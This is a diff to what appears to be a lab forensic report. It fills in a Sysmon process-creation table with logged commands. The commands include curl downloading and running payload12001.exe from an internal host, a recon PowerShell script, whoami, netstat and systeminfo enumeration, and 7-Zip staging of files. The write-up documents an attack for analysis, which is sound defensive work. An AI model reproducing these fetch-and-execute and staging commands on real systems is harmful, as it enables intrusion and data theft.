@@ -355,11 +355,22 @@ tree extracted_vsc_restored/
 
 ### 8.1 Sysmon Event ID 1 Findings
 
-| Timestamp | Process | Parent Process | Command Line |
-| --- | --- | --- | --- |
-| \[TIME\] | \[PROCESS\] | \[PARENT\] | `[COMMAND LINE]` |
-| \[TIME\] | \[PROCESS\] | \[PARENT\] | `[COMMAND LINE]` |
-| \[TIME\] | \[PROCESS\] | \[PARENT\] | `[COMMAND LINE]` |
+<html><body>
+<!--StartFragment--><html><head></head><body><p></p>
+
+Timestamp | Process | Parent Process | Command Line
+-- | -- | -- | --
+10/6/2026 11:43:04 PM | curl.exe | cmd.exe | curl.exe -o C:\Users\champuser\Downloads\payload12001.exe http://10.0.17.37:8000/payload12001.exe
+10/6/2026 11:44:37 PM | payload12001.exe | cmd.exe | C:\Users\champuser\Downloads\payload12001.exe
+10/6/2026 11:50:26 PM | powershell.exe | powershell.exe | powershell C:\Users\champuser\Downloads\recon.ps1
+10/6/2026 11:54:15 PM | whoami.exe | powershell_ise.exe | "C:\Windows\system32\whoami.exe" /all
+10/6/2026 11:54:16 PM | NETSTAT.EXE | powershell_ise.exe | "C:\Windows\system32\NETSTAT.EXE" -ano
+10/6/2026 11:54:17 PM | systeminfo.exe | powershell_ise.exe | "C:\Windows\system32\systeminfo.exe"
+10/6/2026 11:55:04 PM | 7z.exe | cmd.exe | "C:\Program Files\7-Zip\7z.exe" a C:\temp\enum_stage1.7z C:\temp\*.txt
+
+</body></html><!--EndFragment-->
+</body>
+</html>
 
 &#91;SCREENSHOT: Sysmon log retrieval / Event Viewer or `Get-WinEvent` output\]
 
